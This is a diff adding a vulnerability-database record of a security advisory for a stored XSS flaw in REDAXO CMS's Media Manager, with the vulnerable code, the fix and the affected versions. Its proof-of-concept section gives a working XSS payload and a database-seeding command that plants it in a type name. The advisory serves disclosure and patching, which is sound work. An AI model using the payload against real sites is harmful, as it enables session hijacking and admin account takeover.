@@ -1,0 +1,220 @@
+advisory_id: GHSA-mf2p-wjp4-99pq
+datasource_id: github_osv/GHSA-mf2p-wjp4-99pq
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-mf2p-wjp4-99pq/GHSA-mf2p-wjp4-99pq.json
+aliases:
+  - CVE-2026-63001
+summary: |
+  REDAXO: Stored XSS via Unescaped Media Manager Type Name in `mediaIsInUse()`
+  ### Summary
+
+  A stored cross-site scripting (XSS) vulnerability exists in REDAXO CMS 5.x. When an administrator attempts to delete a media file that is referenced by a Media Manager effect, the warning message rendered in the backend includes the type's `name` field without HTML escaping. An attacker with access to the Media Manager addon can store an XSS payload as a type name; the payload executes in the browser of any administrator who subsequently tries to delete a media file linked to that type's effects. This can lead to session hijacking and full backend account takeover.
+
+  ---
+
+  ### Details
+
+  **File:** `redaxo/src/addons/media_manager/lib/media_manager.php`
+  **Function:** `mediaIsInUse()` — registered on the `MEDIA_IS_IN_USE` extension point in `boot.php`
+
+  When `rex_media_service::deleteMedia()` is called, it invokes `rex_mediapool::mediaIsInUse($filename)`, which fires the `MEDIA_IS_IN_USE` extension point. The media_manager addon's handler queries all effects whose `parameters` JSON contains the filename, then constructs an HTML anchor with the type name inserted verbatim:
+
+  ```php
+  // media_manager.php ~line 457  ← VULNERABLE
+  $message = '<a href="javascript:openPage(\'' . rex_url::backendPage(...) . '\')">'
+      . rex_i18n::msg('media_manager') . ' '
+      . rex_i18n::msg('media_manager_effect_name') . ': '
+      . (string) $sql->getValue('name')   // ← NO rex_escape() call
+      . '</a>';
+  ```
+
+  The returned `$message` string is concatenated into the exception message thrown by `deleteMedia()` and rendered by `rex_view::error()` as raw HTML.
+
+  **Contrast with the correct pattern used elsewhere in the same addon:**
+
+  ```php
+  // types.php line 91  ← CORRECT
+  $name = '<b>' . rex_escape($list->getValue('name')) . '</b>';
+  ```
+
+  **Input validation gap:** `types.php` line 200 validates the type name with the rule `NOT_MATCH '{[/\\]}'`, which blocks `{`, `/`, and `\` but permits `<`, `>`, `"`, `'`, and `&` — all characters required to inject HTML.
+
+  ---
+
+  ### PoC
+
+
+  <img width="2074" height="1720" alt="image" src="https://github.com/user-attachments/assets/207f85d3-f4e2-4828-9211-8da36ec9c43d" />
+
+
+  **Test environment:** REDAXO 5.x running at `http://localhost/`
+  **Account required:** Any REDAXO backend administrator
+  **Test credentials:** username `admin` / password `Admin12345!`
+
+  #### Step 1 — Seed test data directly into the database (single CMD command)
+
+  ```cmd
+  docker exec -i 34--core-5x-redaxo-1 php -r "$p=new PDO('mysql:host=db;dbname=redaxo','redaxo','redaxo');$p->exec(\"INSERT IGNORE INTO rex_media(category_id,attributes,filetype,filename,originalname,filesize,width,height,title,createdate,createuser,updatedate,updateuser) VALUES(0,'','image/jpeg','xss_test.jpg','xss_test.jpg',284,1,1,'XSS Test',NOW(),'admin',NOW(),'admin')\");$tid=$p->query(\"SELECT id FROM rex_media_manager_type WHERE name='<img src=x onerror=alert(document.domain)>'\")->fetchColumn();if(!$tid){$p->prepare(\"INSERT INTO rex_media_manager_type(status,name,description,createdate,createuser,updatedate,updateuser) VALUES(1,?,'poc',NOW(),'admin',NOW(),'admin')\")->execute(['<img src=x onerror=alert(document.domain)>']);$tid=$p->lastInsertId();}$p->prepare(\"INSERT IGNORE INTO rex_media_manager_type_effect(type_id,effect,parameters,priority,createdate,createuser,updatedate,updateuser) VALUES(?,'watermark',?,1,NOW(),'admin',NOW(),'admin')\")->execute([$tid,json_encode(['rex_effect_watermark'=>['watermark_image'=>'xss_test.jpg']])]);echo \"OK type_id=$tid\n\";"
+  ```
+
+  #### Step 2 — Place a 1×1 JPEG in the media directory
+
+  ```cmd
+  docker exec 34--core-5x-redaxo-1 sh -c "printf '\xff\xd8\xff\xe0\x00\x10JFIF\x00\x01\x01\x00\x00\x01\x00\x01\x00\x00\xff\xdb\x00C\x00\x08\x06\x06\x07\x06\x05\x08\x07\x07\x07\t\t\x08\n\x0c\x14\r\x0c\x0b\x0b\x0c\x19\x12\x13\x0f\x14\x1d\x1a\x1f\x1e\x1d\x1a\x1c\x1c $.\' \",#\x1c\x1c(7),01444\x1f\x27=82<.342\x1e>\x1b\x1b123\x1e4\x1c\x1f\xff\xc0\x00\x0b\x08\x00\x01\x00\x01\x01\x01\x11\x00\xff\xc4\x00\x1f\x00\x00\x01\x05\x01\x01\x01\x01\x01\x01\x00\x00\x00\x00\x00\x00\x00\x00\x01\x02\x03\x04\x05\x06\x07\x08\t\n\x0b\xff\xda\x00\x08\x01\x01\x00\x00?\x00\xf5\x00\xff\xd9' > /var/www/html/media/xss_test.jpg"
+  ```
+
+  #### Step 3 — Login to the backend
+
+  Open a browser and navigate to:
+
+  ```
+  http://localhost/redaxo/index.php
+  ```
+
+  Login with: **admin** / **Admin12345!**
+
+  #### Step 4 — Trigger the XSS
+
+  Navigate to the media file detail page:
+
+  ```
+  http://localhost/redaxo/index.php?page=mediapool/media&file_id=1
+  ```
+
+  Click the **Delete** button. REDAXO checks whether the file is in use, finds the Watermark effect whose `parameters` JSON references `xss_test.jpg`, and renders the type name in the warning HTML without escaping.
+
+  **Result:** The browser executes `<img src=x onerror=alert(document.domain)>` and an alert dialog showing the current domain appears immediately.
+
+  ---
+
+  ### Impact
+
+  **Vulnerability type:** Stored Cross-Site Scripting (Stored XSS)
+
+  **Who is impacted:**
+  Any backend administrator who attempts to delete a media file that is referenced by a Media Manager effect. A malicious administrator (or an attacker who has compromised any admin account) can pre-plant a payload in a type name. All other administrators who later try to delete affected media files will have the payload executed in their browser sessions.
+
+  **Exploitability:**
+  - Privilege required to plant: Administrator (access to Media Manager addon)
+  - Privilege required to trigger: Administrator (access to Mediapool)
+  - User interaction required: Victim must click "Delete" on a media file
+
+  **Realistic attack scenarios:**
+  - Session cookie theft via `document.cookie` exfiltration (leads to full account takeover)
+  - Credential harvesting by dynamically replacing the login form
+  - CSRF-token extraction to perform authenticated actions on behalf of the victim
+
+  ---
+
+  ### Fix
+
+  Apply `rex_escape()` to the type name before concatenating it into the HTML anchor:
+
+  ```php
+  // media_manager.php — apply rex_escape() to the name value
+  $message = '<a href="javascript:openPage(\'' . rex_url::backendPage(...) . '\')">'
+      . rex_i18n::msg('media_manager') . ' '
+      . rex_i18n::msg('media_manager_effect_name') . ': '
+      . rex_escape((string) $sql->getValue('name'))   // ← ADD rex_escape()
+      . '</a>';
+  ```
+impacted_packages:
+  - purl: pkg:composer/redaxo/source
+    affected_versions: vers:composer/<=5.21.1
+    fixed_versions: vers:composer/5.21.2
+    affected_packages:
+      - pkg:composer/redaxo/source@5.10.0-beta1
+      - pkg:composer/redaxo/source@5.10.0-beta2
+      - pkg:composer/redaxo/source@5.10.0
+      - pkg:composer/redaxo/source@5.10.1
+      - pkg:composer/redaxo/source@5.11.0-beta1
+      - pkg:composer/redaxo/source@5.11.0
+      - pkg:composer/redaxo/source@5.11.1
+      - pkg:composer/redaxo/source@5.11.2
+      - pkg:composer/redaxo/source@5.12.0-beta1
+      - pkg:composer/redaxo/source@5.12.0-beta2
+      - pkg:composer/redaxo/source@5.12.0-beta3
+      - pkg:composer/redaxo/source@5.12.0
+      - pkg:composer/redaxo/source@5.12.1
+      - pkg:composer/redaxo/source@5.13.0-beta1
+      - pkg:composer/redaxo/source@5.13.0-beta2
+      - pkg:composer/redaxo/source@5.13.0
+      - pkg:composer/redaxo/source@5.13.1
+      - pkg:composer/redaxo/source@5.13.2
+      - pkg:composer/redaxo/source@5.13.3
+      - pkg:composer/redaxo/source@5.14.0-beta1
+      - pkg:composer/redaxo/source@5.14.0-beta2
+      - pkg:composer/redaxo/source@5.14.0
+      - pkg:composer/redaxo/source@5.14.1
+      - pkg:composer/redaxo/source@5.14.2
+      - pkg:composer/redaxo/source@5.14.3
+      - pkg:composer/redaxo/source@5.15.0-beta1
+      - pkg:composer/redaxo/source@5.15.0
+      - pkg:composer/redaxo/source@5.15.1
+      - pkg:composer/redaxo/source@5.16.0-beta1
+      - pkg:composer/redaxo/source@5.16.0
+      - pkg:composer/redaxo/source@5.16.1
+      - pkg:composer/redaxo/source@5.17.0
+      - pkg:composer/redaxo/source@5.17.1
+      - pkg:composer/redaxo/source@5.18.0
+      - pkg:composer/redaxo/source@5.18.1
+      - pkg:composer/redaxo/source@5.18.2
+      - pkg:composer/redaxo/source@5.18.3
+      - pkg:composer/redaxo/source@5.19.0
+      - pkg:composer/redaxo/source@5.20.0
+      - pkg:composer/redaxo/source@5.20.1
+      - pkg:composer/redaxo/source@5.20.2
+      - pkg:composer/redaxo/source@5.21.0-beta1
+      - pkg:composer/redaxo/source@5.21.0
+      - pkg:composer/redaxo/source@5.21.1
+    fixed_packages:
+      - pkg:composer/redaxo/source@5.21.2
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/redaxo/core
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/redaxo/core
+        commit: 2daaa3a30570bc76a82f63fd21fb8c9c2cd5dc7c
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '4.8'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:H/UI:R/S:C/C:L/I:L/A:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-mf2p-wjp4-99pq/GHSA-mf2p-wjp4-99pq.json
+  - score: MODERATE
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-79
+references:
+  - url: https://github.com/redaxo/core
+    reference_type:
+    reference_id:
+  - url: https://github.com/redaxo/core/commit/2daaa3a30570bc76a82f63fd21fb8c9c2cd5dc7c
+    reference_type: other
+    reference_id: 2daaa3a30570bc76a82f63fd21fb8c9c2cd5dc7c
+  - url: https://github.com/redaxo/core/releases/tag/5.21.2
+    reference_type: other
+    reference_id: 5.21.2
+  - url: https://github.com/redaxo/core/pull/6581
+    reference_type: other
+    reference_id: 6581
+  - url: https://github.com/redaxo/core/security/advisories/GHSA-mf2p-wjp4-99pq
+    reference_type: other
+    reference_id: GHSA-mf2p-wjp4-99pq
+exploits: []
+status: Published
+date_published: '2026-09-23 14:04:40+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '4.3'
+  risk_score: '2.1'
